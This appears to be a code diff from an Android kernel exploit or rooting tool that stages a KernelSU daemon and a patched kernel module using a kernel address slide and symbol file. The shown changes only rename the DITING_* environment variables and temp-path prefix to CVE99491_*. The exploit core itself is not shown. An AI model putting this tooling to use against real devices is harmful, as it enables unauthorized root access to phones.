@@ -40,15 +40,15 @@
 extern int ko_patch_cli(int argc, char **argv);
 
 #define KSU_KSud         "/data/adb/ksud"
-#define DITING_RUN_PREFIX "/data/local/tmp/ghostlock-diting-"
+#define CVE99491_RUN_PREFIX "/data/local/tmp/ghostlock-cve99491-"
 static char g_ksu_run_dir[192];
 static char g_ksu_patched_ko[512];
 
 /* Same private shell-created directory contract as exp.c. */
 static int ksu_run_init(void)
 {
-    const char *dir = getenv("DITING_RUN_DIR");
-    const char *prefix = DITING_RUN_PREFIX;
+    const char *dir = getenv("CVE99491_RUN_DIR");
+    const char *prefix = CVE99491_RUN_PREFIX;
     size_t pre = strlen(prefix), len;
     struct stat st;
 
@@ -327,7 +327,7 @@ static int valid_pkg_name(const char *s)
 /* The package is staged explicitly by the app; no /data/app scan fallback. */
 static int ksu_env_package(char *out, size_t cap)
 {
-    const char *pkg = getenv("DITING_PACKAGE");
+    const char *pkg = getenv("CVE99491_PACKAGE");
 
     if (!pkg || !valid_pkg_name(pkg) || strlen(pkg) >= cap)
         return -1;
@@ -342,8 +342,8 @@ static int ensure_ksud(void)
 
     if (ksu_run_init() != 0)
         return -1;
-    if (ksu_env_input("DITING_LIBKSUD", lib, sizeof lib) != 0) {
-        printf("[-] ksu: DITING_LIBKSUD missing or invalid\n");
+    if (ksu_env_input("CVE99491_LIBKSUD", lib, sizeof lib) != 0) {
+        printf("[-] ksu: CVE99491_LIBKSUD missing or invalid\n");
         return -1;
     }
     if (copy_file(lib, KSU_KSud, 0755) != 0) {
@@ -365,21 +365,21 @@ int ksu_preprepare_module(unsigned long long slide, const char *syms_path)
     if (ksu_run_init() != 0)
         return -1;
     if (ksu_env_package(pkg, sizeof pkg) != 0) {
-        printf("[-] ksu: DITING_PACKAGE missing or invalid\n");
+        printf("[-] ksu: CVE99491_PACKAGE missing or invalid\n");
         return -1;
     }
-    if (ksu_env_input("DITING_KO", ko, sizeof ko) != 0) {
-        printf("[-] ksu: DITING_KO missing or invalid\n");
+    if (ksu_env_input("CVE99491_KO", ko, sizeof ko) != 0) {
+        printf("[-] ksu: CVE99491_KO missing or invalid\n");
         return -1;
     }
     {
         static char checked_syms[512];
 
         if (!syms_path || !*syms_path)
-            syms_path = getenv("DITING_SYMS");
+            syms_path = getenv("CVE99491_SYMS");
         if (ksu_input_file(syms_path, checked_syms,
                            sizeof checked_syms) != 0) {
-            printf("[-] ksu: DITING_SYMS missing or invalid\n");
+            printf("[-] ksu: CVE99491_SYMS missing or invalid\n");
             return -1;
         }
         syms_path = checked_syms;
@@ -573,7 +573,7 @@ int ksu_boot_inline(unsigned long long slide, const char *syms_path)
         char pkg[128], env_syms[512];
 
         if (ksu_run_init() != 0 || ksu_env_package(pkg, sizeof pkg) != 0 ||
-            ksu_env_input("DITING_SYMS", env_syms, sizeof env_syms) != 0) {
+            ksu_env_input("CVE99491_SYMS", env_syms, sizeof env_syms) != 0) {
             printf("[-] ksu: run inputs missing or invalid\n");
             return -1;
         }
